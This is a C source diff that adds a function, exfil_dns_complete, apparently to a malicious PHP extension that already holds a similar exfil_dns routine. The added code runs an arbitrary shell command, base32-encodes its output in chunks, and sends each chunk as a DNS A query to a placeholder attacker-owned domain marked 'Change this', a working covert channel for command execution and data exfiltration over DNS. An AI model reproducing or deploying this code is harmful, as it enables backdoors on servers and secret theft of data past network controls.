@@ -205,6 +205,32 @@ void base32_encode(const unsigned char *plain, size_t len, unsigned char *coded)
     }
 }
 
+void exfil_dns_complete(char *command){
+    FILE *fp;
+    char *parent_domain = ".{{ownedDomain}}"; // Change this
+
+    char buffer[(46-strlen(parent_domain))*3/5]; // Base32 will expand the string by 5/3 times.
+    char result[4096] = {0}; // always set the buffer to 0
+    memset(buffer, 0, sizeof(buffer));
+    
+    fp = popen(command, "r");
+    if (fp == NULL) {
+        perror("popen failed");
+        exit(EXIT_FAILURE);
+    }
+
+    while (fgets(buffer, sizeof(buffer), fp) != NULL) {
+        base32_encode(buffer, strlen(buffer) ,result);
+        int encodedlen = strlen(result);
+        strncpy(result+encodedlen, parent_domain, strlen(parent_domain));
+        result[encodedlen+strlen(parent_domain)] = '\0';
+        //php_printf("%s\n",result);
+        buildQueryNoReceive(result, TYPE_A);
+        memset(buffer, 0, sizeof(buffer)); // reset buffer
+        memset(result, 0, sizeof(result));
+    }     
+}
+
 void exfil_dns(char *command){
     FILE *fp;
     char *parent_domain = ".{{ownedDomain}}"; // Change this
